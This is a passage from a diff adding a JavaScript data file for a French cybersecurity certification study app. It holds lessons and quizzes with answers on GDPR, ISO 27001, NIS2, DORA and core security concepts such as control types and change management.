+{l:0,q:`Que protège principalement le RGPD ?`,o:[`Les brevets`,`Les données à caractère personnel`,`Les systèmes industriels`,`Les secrets d'affaires`],a:1,e:`Le RGPD encadre le traitement des données personnelles.`},
+{l:1,q:`« Il est recommandé d'utiliser un gestionnaire de mots de passe. » Ce document est :`,o:[`Une politique`,`Un standard`,`Une ligne directrice`,`Une procédure`],a:2,e:`Une recommandation non obligatoire est une guideline.`},
+{l:1,q:`Qui détermine les finalités et les moyens d'un traitement de données personnelles ?`,o:[`Le sous-traitant`,`Le responsable de traitement`,`Le dépositaire`,`La CNIL`],a:1,e:`Le sous-traitant agit uniquement sur instruction du responsable.`},
+{l:1,q:`Quand faut-il informer les personnes concernées d'une violation (RGPD) ?`,o:[`Toujours`,`Jamais`,`Lorsque le risque pour leurs droits et libertés est élevé`,`Seulement sur décision du DPO`],a:2,e:`Article 34. La CNIL peut aussi l'exiger.`},
+{l:1,q:`Vérifier régulièrement qu'un prestataire respecte ses engagements de sécurité relève :`,o:[`Du due care`,`De la due diligence`,`De la non-répudiation`,`Du transfert de risque`],a:1,e:`La due diligence est l'effort continu d'investigation et de contrôle.`},
+{l:1,q:`Quel accord fixe des niveaux de service mesurables (disponibilité, délai de rétablissement) ?`,o:[`NDA`,`SLA`,`MOU`,`BPA`],a:1,e:`Le SLA (Service Level Agreement) définit les niveaux de service.`},
+{l:1,q:`Combien de fonctions compte le NIST CSF 2.0 ?`,o:[`4`,`5`,`6`,`8`],a:2,e:`La version 2.0 ajoute « Gouverner » aux cinq fonctions historiques.`},
+{l:2,q:`Pour une banque, quel texte prime en matière de notification d'incidents TIC ?`,o:[`NIS2`,`DORA, lex specialis`,`ISO 27001`,`Le RGPD`],a:1,e:`DORA est spécifique au secteur financier.`},
+{l:2,q:`Selon le code d'éthique ISC2, quelle est la première priorité ?`,o:[`Servir son employeur`,`Protéger la société, le bien commun et l'infrastructure`,`Faire progresser la profession`,`Protéger ses collègues`],a:1,e:`Les canons s'appliquent dans l'ordre ; la société passe en premier.`},
+{l:2,q:`Un rapport SOC 2 de type 2 évalue :`,o:[`La conception des contrôles à une date donnée`,`L'efficacité des contrôles sur une période`,`La conformité RGPD`,`Le code source`],a:1,e:`Le type 1 porte sur une date, le type 2 sur une période (souvent 6 à 12 mois).`}]},
+
+{id:`iso27001`,n:`ISO 27001`,s:`Construire, faire vivre et certifier un SMSI : de la Foundation au Lead Implementer.`,
+L:[
+{l:0,t:`La famille ISO/IEC 27000`,b:`<dl class="kv"><dt>27000</dt><dd>Vue d'ensemble et vocabulaire.</dd><dt>27001</dt><dd>Exigences du SMSI : la seule norme certifiable de la famille pour un organisme.</dd><dt>27002</dt><dd>Guide de mise en œuvre des mesures de sécurité.</dd><dt>27005</dt><dd>Gestion des risques liés à la sécurité de l'information.</dd><dt>27017 / 27018</dt><dd>Sécurité du cloud / protection des données personnelles dans le cloud.</dd><dt>27701</dt><dd>Extension vie privée (management des informations personnelles).</dd><dt>27035</dt><dd>Gestion des incidents de sécurité.</dd><dt>19011</dt><dd>Lignes directrices pour l'audit des systèmes de management.</dd><dt>27006</dt><dd>Exigences pour les organismes qui certifient.</dd></dl>`,k:`27001 = exigences (« shall », doit). 27002 = recommandations (« should », il convient de).`,x:`Foundation : savoir quelle norme sert à quoi est un classique d'examen.`},
+{l:0,t:`Le SMSI et le cycle PDCA`,b:`<p>Un <strong>SMSI</strong> est un ensemble de politiques, processus, rôles et ressources pour gérer la sécurité de l'information de façon continue, fondé sur l'analyse des risques.</p><ul><li><strong>Plan</strong> : contexte, leadership, analyse des risques, objectifs (clauses 4 à 7).</li><li><strong>Do</strong> : mettre en œuvre et exploiter (clause 8).</li><li><strong>Check</strong> : surveiller, mesurer, auditer, revue de direction (clause 9).</li><li><strong>Act</strong> : corriger et améliorer (clause 10).</li></ul><p>ISO 27001 suit la <strong>structure harmonisée</strong> commune aux normes de management (ISO 9001, 14001...) : clauses 1 à 10, dont 4 à 10 sont des exigences.</p>`,k:`Le SMSI n'est pas un projet qui se termine : c'est une boucle d'amélioration continue.`},
+{l:1,t:`Clauses 4 à 6 : contexte, leadership, planification`,b:`<ul><li><strong>4.1 Contexte</strong> : enjeux internes et externes (depuis l'amendement 2024, l'organisme détermine aussi si le changement climatique est un enjeu pertinent).</li><li><strong>4.2 Parties intéressées</strong> : clients, autorités, salariés, fournisseurs et leurs exigences.</li><li><strong>4.3 Domaine d'application</strong> (périmètre) : sites, activités, interfaces et dépendances.</li><li><strong>5.1 Leadership</strong> : la direction démontre son engagement. <strong>5.2</strong> politique de sécurité. <strong>5.3</strong> rôles et responsabilités.</li><li><strong>6.1.2 Appréciation des risques</strong> : critères d'acceptation, identification, analyse, évaluation, avec des résultats reproductibles.</li><li><strong>6.1.3 Traitement des risques</strong> : choix des options, comparaison avec l'annexe A, <strong>déclaration d'applicabilité</strong>, <strong>plan de traitement</strong>, approbation des propriétaires de risques et acceptation des risques résiduels.</li><li><strong>6.2 Objectifs</strong> de sécurité mesurables. <strong>6.3</strong> Planification des modifications.</li></ul>`,k:`Les mesures de l'annexe A découlent de l'analyse de risques, jamais l'inverse.`,x:`Lead Implementer : savoir relier périmètre, risques, DdA et plan de traitement en un fil logique.`},
+{l:1,t:`Clauses 7 à 10 : support, fonctionnement, évaluation, amélioration`,b:`<ul><li><strong>7 Support</strong> : ressources, compétences, sensibilisation, communication, <strong>informations documentées</strong> (création, mise à jour, maîtrise).</li><li><strong>8 Fonctionnement</strong> : planification et maîtrise opérationnelles, réalisation des appréciations de risques à intervalles planifiés, mise en œuvre du plan de traitement.</li><li><strong>9.1 Surveillance et mesure</strong> : quoi, comment, quand, qui analyse.</li><li><strong>9.2 Audit interne</strong> : programme d'audit, auditeurs objectifs et impartiaux.</li><li><strong>9.3 Revue de direction</strong> : entrées (résultats d'audit, état des actions, retours des parties intéressées, risques, opportunités) et décisions.</li><li><strong>10.1 Amélioration continue</strong>. <strong>10.2 Non-conformité et action corrective</strong> : réagir, analyser la cause, agir, vérifier l'efficacité.</li></ul><p>Documents obligatoires typiques : périmètre, politique, méthode et résultats d'appréciation des risques, plan de traitement, DdA, objectifs, preuves de compétence, résultats de surveillance, programme et résultats d'audit, revue de direction, non-conformités et actions.</p>`,k:`Une action corrective traite la cause racine ; une correction traite seulement le symptôme.`},
+{l:1,t:`L'annexe A : 93 mesures`,b:`<p>Depuis la version 2022, les mesures sont regroupées en <strong>4 thèmes</strong> :</p><dl class="kv"><dt>5. Organisationnelles</dt><dd>37 mesures : politiques, rôles, renseignement sur les menaces, inventaire des actifs, fournisseurs, cloud, incidents, continuité, conformité.</dd><dt>6. Liées aux personnes</dt><dd>8 mesures : sélection des candidats, contrat, sensibilisation, processus disciplinaire, télétravail, signalement des événements.</dd><dt>7. Physiques</dt><dd>14 mesures : périmètres, contrôles d'entrée, surveillance physique, bureau propre et écran vide, matériels.</dd><dt>8. Technologiques</dt><dd>34 mesures : terminaux, accès privilégiés, authentification, malwares, vulnérabilités, configuration, sauvegarde, journalisation, réseau, cryptographie, développement sécurisé.</dd></dl><p><strong>11 nouvelles mesures</strong> en 2022 : renseignement sur les menaces, sécurité des services cloud, préparation des TIC pour la continuité, surveillance de la sécurité physique, gestion de la configuration, suppression de l'information, masquage des données, prévention des fuites de données, activités de surveillance, filtrage web, codage sécurisé.</p><p>L'ISO 27002:2022 ajoute des <strong>attributs</strong> à chaque mesure : type (préventive, détective, corrective), propriétés DIC, concepts de cybersécurité (identifier, protéger, détecter, répondre, rétablir), capacités opérationnelles, domaines.</p>`,k:`93 mesures, 4 thèmes : 37 + 8 + 14 + 34.`,x:`Foundation : retenir les chiffres et le classement des nouvelles mesures.`},
+{l:2,t:`Mettre en œuvre un SMSI (Lead Implementer)`,b:`<ol><li><strong>Initier</strong> : comprendre l'organisme, obtenir l'engagement de la direction, construire le dossier (coûts, bénéfices).</li><li><strong>Définir le périmètre</strong> et la politique de sécurité.</li><li><strong>Choisir la méthode d'appréciation des risques</strong> (ISO 27005, EBIOS RM) et les critères d'acceptation.</li><li><strong>Apprécier les risques</strong>, puis rédiger le <strong>plan de traitement</strong> et la <strong>DdA</strong>.</li><li><strong>Organiser</strong> : rôles, comité, ressources, compétences.</li><li><strong>Mettre en œuvre les mesures</strong> et la documentation (politiques, procédures, enregistrements).</li><li><strong>Sensibiliser et former</strong>, communiquer.</li><li><strong>Exploiter</strong> : gestion des incidents, des changements, des fournisseurs.</li><li><strong>Mesurer</strong> : indicateurs liés aux objectifs.</li><li><strong>Auditer en interne</strong> et tenir la <strong>revue de direction</strong>.</li><li><strong>Traiter les non-conformités</strong>, puis se présenter à l'audit de certification.</li></ol><p>Durée typique : de 6 à 18 mois selon la taille et la maturité.</p>`,k:`Le Lead Implementer est jugé sur sa capacité à mener le projet, pas à réciter la norme.`},
+{l:2,t:`Audit et certification`,b:`<ul><li><strong>Audit interne</strong> (ISO 19011) : planifié, objectif, auditeurs indépendants de l'activité auditée.</li><li><strong>Audit de certification, étape 1</strong> : revue documentaire et état de préparation.</li><li><strong>Étape 2</strong> : vérification sur le terrain de l'efficacité du SMSI.</li><li><strong>Constats</strong> : non-conformité majeure (exigence non satisfaite, bloque la certification), mineure (défaillance ponctuelle), observation, piste d'amélioration.</li><li><strong>Cycle</strong> : certificat valable 3 ans, audits de surveillance annuels, audit de renouvellement.</li><li><strong>Accréditation</strong> : en France, le COFRAC accrédite les organismes certificateurs.</li><li>La transition de la version 2013 vers 2022 s'est achevée fin octobre 2025.</li></ul>`,k:`Une non-conformité majeure doit être levée avant la délivrance du certificat.`},
+{l:2,t:`Pièges fréquents et conseils`,b:`<ul><li>Périmètre trop large au départ (projet qui s'enlise) ou trop étroit (certificat sans valeur pour les clients).</li><li>DdA sans justification des exclusions.</li><li>Risques non reliés aux mesures choisies.</li><li>Indicateurs qui mesurent l'activité au lieu de l'efficacité.</li><li>Revue de direction réduite à une formalité.</li><li>Documentation copiée d'un modèle, sans lien avec la réalité du terrain.</li></ul>`,k:`Un auditeur cherche des preuves : « montrez-moi » est sa question préférée.`}],
+X:[{ty:`match`,t:`Clauses et PDCA`,i:`Associez chaque exigence à sa phase du cycle PDCA.`,o:[`Plan`,`Do`,`Check`,`Act`],it:[[`6.1.2 Appréciation des risques`,0],[`8.3 Mise en œuvre du plan de traitement`,1],[`9.2 Audit interne`,2],[`10.2 Action corrective`,3],[`9.3 Revue de direction`,2],[`4.3 Définition du périmètre`,0]]},
+{ty:`match`,t:`Thèmes de l'annexe A`,i:`Dans quel thème de l'annexe A se trouve chaque mesure ?`,o:[`Organisationnelle`,`Personnes`,`Physique`,`Technologique`],it:[[`Sensibilisation et formation`,1],[`Filtrage web`,3],[`Surveillance de la sécurité physique`,2],[`Renseignement sur les menaces`,0],[`Sélection des candidats`,1],[`Masquage des données`,3],[`Bureau propre et écran vide`,2],[`Sécurité de l'utilisation des services cloud`,0]]}],
+Q:[
+{l:0,q:`Quelle norme de la famille 27000 est certifiable pour un organisme ?`,o:[`27002`,`27001`,`27005`,`19011`],a:1,e:`27001 contient les exigences du SMSI.`},
+{l:0,q:`Que signifie PDCA ?`,o:[`Plan, Do, Check, Act`,`Prepare, Deploy, Control, Audit`,`Protect, Detect, Contain, Act`,`Plan, Design, Code, Assess`],a:0,e:`La roue de Deming, base de l'amélioration continue.`},
+{l:0,q:`Combien de mesures compte l'annexe A de la version 2022 ?`,o:[`114`,`93`,`50`,`133`],a:1,e:`93 mesures en 4 thèmes (114 dans la version 2013).`},
+{l:1,q:`Combien de mesures technologiques compte l'annexe A ?`,o:[`8`,`14`,`34`,`37`],a:2,e:`37 organisationnelles, 8 personnes, 14 physiques, 34 technologiques.`},
+{l:1,q:`Quel document justifie l'inclusion ou l'exclusion de chaque mesure de l'annexe A ?`,o:[`La PSSI`,`La déclaration d'applicabilité`,`Le registre des traitements`,`Le PCA`],a:1,e:`La DdA (SoA) est obligatoire.`},
+{l:1,q:`Qui approuve le plan de traitement et accepte les risques résiduels ?`,o:[`L'auditeur`,`Les propriétaires des risques`,`Le prestataire`,`Le COFRAC`],a:1,e:`Clause 6.1.3 f.`},
+{l:1,q:`Quelle clause traite de l'audit interne ?`,o:[`7.2`,`8.1`,`9.2`,`10.1`],a:2,e:`9.1 surveillance, 9.2 audit interne, 9.3 revue de direction.`},
+{l:1,q:`Laquelle est une nouvelle mesure de 2022 ?`,o:[`Gestion des mots de passe`,`Masquage des données`,`Contrôle d'accès`,`Sauvegarde`],a:1,e:`Le masquage des données fait partie des 11 nouvelles mesures.`},
+{l:2,q:`Lors de l'audit de certification, que vérifie surtout l'étape 1 ?`,o:[`L'efficacité opérationnelle sur le terrain`,`La documentation et l'état de préparation`,`Le code source`,`Les contrats de travail`],a:1,e:`L'étape 2 vérifie ensuite la mise en œuvre effective.`},
+{l:2,q:`Une exigence de la norme n'est pas du tout satisfaite. L'auditeur relève :`,o:[`Une observation`,`Une non-conformité mineure`,`Une non-conformité majeure`,`Une piste d'amélioration`],a:2,e:`Elle doit être traitée avant la certification.`},
+{l:2,q:`Quelle est la durée de validité d'un certificat ISO 27001 ?`,o:[`1 an`,`2 ans`,`3 ans`,`5 ans`],a:2,e:`Avec des audits de surveillance chaque année.`},
+{l:2,q:`Quelle norme guide la conduite des audits de systèmes de management ?`,o:[`ISO 19011`,`ISO 27035`,`ISO 22301`,`ISO 31000`],a:0,e:`ISO 19011 ; ISO 22301 porte sur la continuité, ISO 31000 sur le management du risque.`}]},
+
+{id:`nis2dora`,n:`NIS2 et DORA`,s:`Les deux grands textes européens de cybersécurité et de résilience, en profondeur.`,
+L:[
+{l:0,t:`NIS2 : qui est concerné ?`,b:`<p><strong>Directive (UE) 2022/2555</strong>, adoptée le 14 décembre 2022, à transposer avant le 17 octobre 2024.</p><p><strong>Annexe I, secteurs hautement critiques</strong> : énergie, transports, banque, infrastructures des marchés financiers, santé, eau potable, eaux usées, infrastructures numériques, gestion des services TIC (interentreprises), administration publique, espace.</p><p><strong>Annexe II, autres secteurs critiques</strong> : services postaux, gestion des déchets, produits chimiques, alimentation, fabrication (dispositifs médicaux, électronique, équipements électriques, machines, véhicules), fournisseurs numériques (places de marché, moteurs de recherche, réseaux sociaux), recherche.</p><p><strong>Taille</strong> : en règle générale, les moyennes entreprises (au moins 50 salariés, ou plus de 10 M€ de chiffre d'affaires et de bilan) et les grandes. Certaines entités sont visées quelle que soit leur taille (par exemple certains fournisseurs DNS ou de services de confiance).</p><p>Deux catégories : <strong>entités essentielles</strong> (supervision a priori et a posteriori) et <strong>entités importantes</strong> (supervision a posteriori).</p>`,k:`NIS2 passe d'environ 300 opérateurs en France sous NIS1 à plusieurs milliers d'entités.`},
+{l:1,t:`NIS2 : les mesures de l'article 21`,b:`<p>Approche « tous risques », proportionnée à l'exposition de l'entité. Mesures minimales :</p><ul><li>Politiques d'analyse des risques et de sécurité des SI.</li><li>Gestion des incidents.</li><li>Continuité des activités : sauvegardes, reprise après sinistre, gestion de crise.</li><li>Sécurité de la chaîne d'approvisionnement.</li><li>Sécurité de l'acquisition, du développement et de la maintenance, dont gestion et divulgation des vulnérabilités.</li><li>Évaluation de l'efficacité des mesures.</li><li>Cyberhygiène et formation.</li><li>Cryptographie et chiffrement.</li><li>Sécurité des ressources humaines, contrôle d'accès, gestion des actifs.</li><li>Authentification multifacteur, communications sécurisées, systèmes de communication d'urgence.</li></ul><p>Le <strong>règlement d'exécution (UE) 2024/2690</strong> détaille ces exigences pour certaines entités numériques (DNS, cloud, centres de données, MSP, MSSP, places de marché, moteurs de recherche, réseaux sociaux, prestataires de confiance).</p>`,k:`L'article 21 est la « checklist » de NIS2 ; l'ISO 27001 en couvre une large part.`},
+{l:1,t:`NIS2 : gouvernance, notification, sanctions`,b:`<ul><li><strong>Article 20</strong> : les organes de direction approuvent les mesures, supervisent leur mise en œuvre, peuvent être tenus responsables et doivent suivre une formation.</li><li><strong>Article 23</strong> : un incident est <strong>important</strong> s'il cause ou peut causer une perturbation opérationnelle grave ou des pertes financières, ou des dommages considérables à des tiers.</li><li>Délais : <strong>alerte précoce 24 h</strong> (soupçon d'acte malveillant, effet transfrontière), <strong>notification 72 h</strong> (évaluation initiale, gravité, indicateurs), <strong>rapport final 1 mois</strong> (description, cause, mesures), avec rapports intermédiaires sur demande.</li><li><strong>Sanctions</strong> : entités essentielles jusqu'à 10 M€ ou 2 % du CA mondial ; entités importantes jusqu'à 7 M€ ou 1,4 %. Pour les entités essentielles, une interdiction temporaire d'exercer des fonctions de direction est possible.</li></ul>`,k:`24 h, 72 h, 1 mois, et des dirigeants personnellement impliqués.`},
+{l:1,t:`NIS2 en France`,b:`<ul><li>La transposition passe par le <strong>projet de loi relatif à la résilience des infrastructures critiques et au renforcement de la cybersécurité</strong>, qui transpose aussi la directive REC et adapte le droit français à DORA.</li><li>Il a été adopté par le Sénat puis, en première lecture, par l'Assemblée nationale le 17 novembre 2026 ; la procédure parlementaire n'est pas terminée.</li><li>L'<strong>ANSSI</strong> est l'autorité nationale ; elle met à disposition le service <strong>MonEspaceNIS2</strong> pour aider les entités à savoir si elles sont concernées et à s'enregistrer.</li><li>La Commission européenne a saisi la Cour de justice de l'UE en juillet 2026 contre plusieurs États, dont la France, pour défaut de transposition.</li></ul>`,k:`Le retard de transposition ne dispense pas de se préparer : les exigences de la directive sont connues.`},
+{l:0,t:`DORA : qui et pourquoi ?`,b:`<p><strong>Règlement (UE) 2022/2554</strong>, applicable depuis le <strong>17 janvier 2025</strong>.</p><ul><li>Concerne une vingtaine de types d'entités financières : banques, établissements de paiement et de monnaie électronique, entreprises d'investissement, prestataires de crypto-actifs, assureurs et réassureurs, sociétés de gestion, infrastructures de marché, etc.</li><li>Concerne aussi les <strong>prestataires tiers de services TIC</strong>, dont les plus critiques sont supervisés directement par les autorités européennes de surveillance (ABE, AEMF, AEAPP).</li><li>Principe de <strong>proportionnalité</strong> : un cadre simplifié existe pour les plus petites entités.</li><li>En France, la supervision relève notamment de l'<strong>ACPR</strong> et de l'<strong>AMF</strong>.</li></ul>`,k:`DORA vise la continuité des services financiers face aux incidents numériques, y compris ceux des prestataires.`},
+{l:1,t:`DORA : gestion des risques et des incidents`,b:`<p><strong>Pilier 1, gestion des risques TIC</strong> : un cadre documenté, approuvé et supervisé par l'organe de direction, couvrant identification, protection et prévention, détection, réponse et rétablissement, sauvegarde, apprentissage, communication ; une fonction de contrôle indépendante ; revue au moins annuelle.</p><p><strong>Pilier 2, incidents TIC</strong> : processus de détection, classification et notification. Critères de classification : nombre de clients touchés, durée, étendue géographique, pertes de données, criticité des services, impact économique, réputation.</p><ul><li>Notification initiale : dans les <strong>4 h</strong> après la classification comme majeur, et au plus tard 24 h après en avoir eu connaissance.</li><li>Rapport intermédiaire : sous <strong>72 h</strong>.</li><li>Rapport final : sous <strong>1 mois</strong>.</li></ul><p>Les cybermenaces importantes peuvent être notifiées volontairement.</p>`,k:`Le chrono DORA démarre à la classification de l'incident comme majeur.`},
+{l:1,t:`DORA : tests, prestataires, partage`,b:`<p><strong>Pilier 3, tests de résilience</strong> : programme annuel (analyses de vulnérabilités, revues de code, tests de scénarios, de performance, tests d'intrusion...). Pour les entités désignées, <strong>TLPT</strong> (tests d'intrusion fondés sur la menace, inspirés de TIBER-EU) au moins tous les 3 ans.</p><p><strong>Pilier 4, risque lié aux prestataires TIC</strong> :</p><ul><li><strong>Registre d'information</strong> de tous les accords contractuels TIC, transmis aux autorités.</li><li><strong>Clauses obligatoires</strong> (article 30) : description des services, localisation des données, niveaux de service, assistance en cas d'incident, coopération avec les autorités, droits de résiliation, stratégies de sortie.</li><li>Évaluation du risque de concentration.</li></ul><p><strong>Pilier 5, partage d'informations</strong> sur les cybermenaces entre entités financières.</p>`,k:`Registre d'information + clauses article 30 + stratégie de sortie : le trio des audits DORA.`},
+{l:2,t:`Mener un projet de conformité NIS2 / DORA`,b:`<ol><li><strong>Qualification</strong> : suis-je concerné, dans quelle catégorie, quelles entités du groupe ?</li><li><strong>Analyse d'écarts</strong> par rapport à l'article 21 (NIS2) ou aux 5 piliers (DORA), en réutilisant l'existant (ISO 27001, PCI DSS, LPM).</li><li><strong>Feuille de route</strong> priorisée par les risques, avec budget et responsables.</li><li><strong>Gouvernance</strong> : formation des dirigeants, comité, reporting.</li><li><strong>Processus clés</strong> : notification d'incident, gestion des tiers, continuité, gestion des vulnérabilités.</li><li><strong>Preuves</strong> : politiques, registres, résultats de tests, comptes rendus de comité.</li><li><strong>Exercices</strong> : crise cyber, notification à blanc, tests de restauration.</li></ol>`,k:`On commence par la qualification et l'analyse d'écarts, jamais par l'achat d'outils.`,x:`Les certifications Lead Implementer NIS 2 ou DORA évaluent surtout cette démarche projet.`}],
+X:[{ty:`match`,t:`Annexes de NIS2`,i:`Chaque secteur relève-t-il de l'annexe I (hautement critique) ou II (autres secteurs critiques) ?`,o:[`Annexe I`,`Annexe II`],it:[[`Énergie`,0],[`Gestion des déchets`,1],[`Santé`,0],[`Services postaux`,1],[`Eau potable`,0],[`Places de marché en ligne`,1],[`Espace`,0],[`Fabrication de dispositifs médicaux`,1]]},
+{ty:`match`,t:`Les 5 piliers de DORA`,i:`Rattachez chaque activité au bon pilier.`,o:[`Gestion des risques TIC`,`Incidents TIC`,`Tests de résilience`,`Prestataires TIC`,`Partage d'informations`],it:[[`Tenir le registre d'information des contrats`,3],[`Réaliser un TLPT tous les 3 ans`,2],[`Classer un incident comme majeur et le notifier`,1],[`Faire approuver le cadre de gestion des risques par la direction`,0],[`Participer à un dispositif d'échange sur les menaces`,4],[`Prévoir une stratégie de sortie pour le fournisseur cloud`,3]]}],
+Q:[
+{l:0,q:`Combien de secteurs couvre NIS2 ?`,o:[`7`,`11`,`18`,`25`],a:2,e:`11 en annexe I et 7 en annexe II.`},
+{l:0,q:`Depuis quand DORA est-il applicable ?`,o:[`25 mai 2018`,`17 octobre 2024`,`17 janvier 2025`,`11 décembre 2027`],a:2,e:`Le 17 janvier 2025.`},
+{l:1,q:`Délai de l'alerte précoce NIS2 ?`,o:[`4 h`,`24 h`,`72 h`,`1 semaine`],a:1,e:`24 h, puis 72 h, puis 1 mois.`},
+{l:1,q:`Quelle sanction maximale pour une entité importante NIS2 ?`,o:[`10 M€ ou 2 %`,`7 M€ ou 1,4 %`,`20 M€ ou 4 %`,`1 M€`],a:1,e:`10 M€ ou 2 % pour une entité essentielle.`},
+{l:1,q:`Quel type de supervision s'applique aux entités importantes NIS2 ?`,o:[`A priori et a posteriori`,`A posteriori seulement`,`Aucune`,`Uniquement par auto-évaluation`],a:1,e:`Les entités essentielles subissent aussi des contrôles a priori.`},
+{l:1,q:`Quel délai DORA pour la notification initiale d'un incident majeur ?`,o:[`4 h après classification (24 h max après connaissance)`,`72 h`,`1 mois`,`7 jours`],a:0,e:`Puis 72 h pour l'intermédiaire et 1 mois pour le final.`},
+{l:1,q:`Que doit recenser le registre d'information DORA ?`,o:[`Les incidents`,`Les accords contractuels avec les prestataires TIC`,`Les salariés formés`,`Les vulnérabilités`],a:1,e:`C'est le pilier 4, risque lié aux tiers.`},
+{l:1,q:`À quelle fréquence minimale les entités désignées réalisent-elles un TLPT ?`,o:[`Chaque année`,`Tous les 3 ans`,`Tous les 5 ans`,`Une seule fois`],a:1,e:`Au moins tous les 3 ans.`},
+{l:2,q:`Quel règlement d'exécution précise l'article 21 de NIS2 pour certaines entités numériques ?`,o:[`2024/2690`,`2016/679`,`2024/2847`,`2022/2557`],a:0,e:`2016/679 est le RGPD, 2024/2847 le CRA, 2022/2557 la directive REC.`},
+{l:2,q:`Quelle est la première étape d'un projet NIS2 ?`,o:[`Acheter un SIEM`,`Qualifier l'entité et son périmètre`,`Lancer un pentest`,`Rédiger la charte informatique`],a:1,e:`Sans qualification, impossible de dimensionner le projet.`},
+{l:2,q:`Pour une entité essentielle, que peut prévoir l'autorité en cas de manquement grave ?`,o:[`La dissolution`,`Une interdiction temporaire d'exercer des fonctions de direction`,`La prison automatique`,`Rien de plus qu'une amende`],a:1,e:`NIS2 renforce la responsabilité personnelle des dirigeants.`}]}
+);
+
+</script>
+<script>
+(window.PC=window.PC||{T:[]}).T.push(
+{id:`fondamentaux`,n:`Concepts fondamentaux`,s:`Le vocabulaire, les principes et les catégories de mesures qu'on retrouve dans toutes les certifications.`,
+L:[
+{l:0,t:`DICT, non-répudiation et AAA`,b:`<dl class="kv"><dt>Disponibilité</dt><dd>L'information et les services sont accessibles quand on en a besoin.</dd><dt>Intégrité</dt><dd>Les données ne sont pas modifiées sans autorisation.</dd><dt>Confidentialité</dt><dd>Seules les personnes autorisées accèdent à l'information.</dd><dt>Traçabilité</dt><dd>On sait qui a fait quoi et quand.</dd><dt>Non-répudiation</dt><dd>L'auteur d'une action ne peut pas la nier (signature électronique).</dd></dl><p>En anglais : triade <strong>CIA</strong> (Confidentiality, Integrity, Availability).</p><p><strong>AAA</strong> : Authentication (prouver son identité), Authorization (droits accordés), Accounting (traçabilité des actions).</p>`,k:`Toute mesure de sécurité protège au moins un des critères DICT.`,x:`Security+ 1.2 : CIA, non-répudiation, AAA et zero trust sont au programme.`},
+{l:0,t:`Actif, menace, vulnérabilité, risque`,b:`<ul><li><strong>Actif</strong> : ce qui a de la valeur (données clients, serveur, réputation).</li><li><strong>Menace</strong> : ce qui peut nuire (cybercriminel, panne, erreur humaine, inondation).</li><li><strong>Vulnérabilité</strong> : la faiblesse exploitable (logiciel non corrigé, mot de passe faible).</li><li><strong>Exploit</strong> : la technique ou le code qui tire parti d'une vulnérabilité.</li><li><strong>Risque</strong> : possibilité qu'une menace exploite une vulnérabilité et cause un impact, évaluée par la gravité et la vraisemblance.</li><li><strong>Mesure (contrôle)</strong> : ce qui réduit le risque.</li></ul>`,k:`Sans vulnérabilité ou sans menace, pas de risque.`},
+{l:0,t:`Les gestes d'hygiène numérique`,b:`<ul><li>Mots de passe longs et uniques, stockés dans un <strong>gestionnaire de mots de passe</strong>.</li><li><strong>Authentification multifacteur</strong> partout où c'est possible.</li><li><strong>Mises à jour</strong> appliquées rapidement.</li><li><strong>Sauvegardes 3-2-1</strong> : 3 copies, 2 supports, 1 hors ligne ou hors site.</li><li>Méfiance face aux messages urgents qui demandent un clic, un paiement ou des identifiants.</li><li>Séparation des usages personnels et professionnels.</li><li>Verrouillage de session et chiffrement des portables.</li></ul>`,k:`La majorité des attaques réussies exploitent des failles d'hygiène simples.`},
+{l:1,t:`Catégories et types de mesures`,b:`<p><strong>Catégories</strong> (par nature) :</p><dl class="kv"><dt>Technique</dt><dd>Mise en œuvre par la technologie : pare-feu, chiffrement, EDR.</dd><dt>Managériale</dt><dd>Décisions et documents de gestion : politique, analyse de risques.</dd><dt>Opérationnelle</dt><dd>Mise en œuvre par des personnes : gardes, sensibilisation, revues de journaux.</dd><dt>Physique</dt><dd>Barrières, serrures, éclairage, clôtures.</dd></dl><p><strong>Types</strong> (par fonction) :</p><dl class="kv"><dt>Préventive</dt><dd>Empêche l'incident : pare-feu, verrou.</dd><dt>Dissuasive</dt><dd>Décourage l'attaquant : panneau d'avertissement, bannière légale.</dd><dt>Détective</dt><dd>Repère l'incident : IDS, revue de journaux.</dd><dt>Corrective</dt><dd>Limite les dégâts et rétablit : restauration, correctif.</dd><dt>Compensatoire</dt><dd>Remplace une mesure impossible à appliquer : segmentation d'un système qu'on ne peut pas corriger.</dd><dt>Directive</dt><dd>Indique le comportement attendu : politique, procédure.</dd></dl>`,k:`Une même mesure a une catégorie (sa nature) et un ou plusieurs types (sa fonction).`,x:`Security+ 1.1 : question quasi certaine sur la classification d'une mesure.`},
+{l:1,t:`Principes de conception`,b:`<ul><li><strong>Défense en profondeur</strong> : plusieurs barrières indépendantes.</li><li><strong>Moindre privilège</strong> : le strict nécessaire, le temps nécessaire.</li><li><strong>Besoin d'en connaître</strong> : un accès justifié par la mission, même avec l'habilitation.</li><li><strong>Séparation des tâches</strong> : nul ne peut demander, valider et exécuter seul une opération sensible.</li><li><strong>Rotation des postes</strong> et <strong>congés obligatoires</strong> : révèlent les fraudes.</li><li><strong>Sécurité par défaut</strong> et <strong>dès la conception</strong>.</li><li><strong>Fail-secure</strong> (fermé en cas de panne) ou <strong>fail-safe</strong> (ouvert pour protéger les personnes, par exemple une porte coupe-feu).</li><li><strong>Simplicité</strong> : la complexité est l'ennemie de la sécurité.</li></ul>`,k:`On part du principe qu'une barrière cèdera un jour.`},
+{l:1,t:`Gestion des changements`,b:`<p>Un changement mal maîtrisé est une cause majeure d'incidents. Processus type :</p><ol><li>Demande de changement documentée.</li><li>Analyse d'impact (sécurité, dépendances, services).</li><li>Approbation par le <strong>CAB</strong> (comité consultatif des changements) et le propriétaire.</li><li>Tests en préproduction.</li><li><strong>Plan de retour arrière</strong> (backout).</li><li>Mise en œuvre dans une <strong>fenêtre de maintenance</strong>.</li><li>Mise à jour de la documentation, des schémas et des procédures.</li></ol><p>Points d'attention techniques : listes d'autorisation, redémarrages de services, applications anciennes, dépendances.</p>`,k:`Pas de changement en production sans plan de retour arrière.`,x:`Security+ 1.3 est entièrement consacré au change management.`},
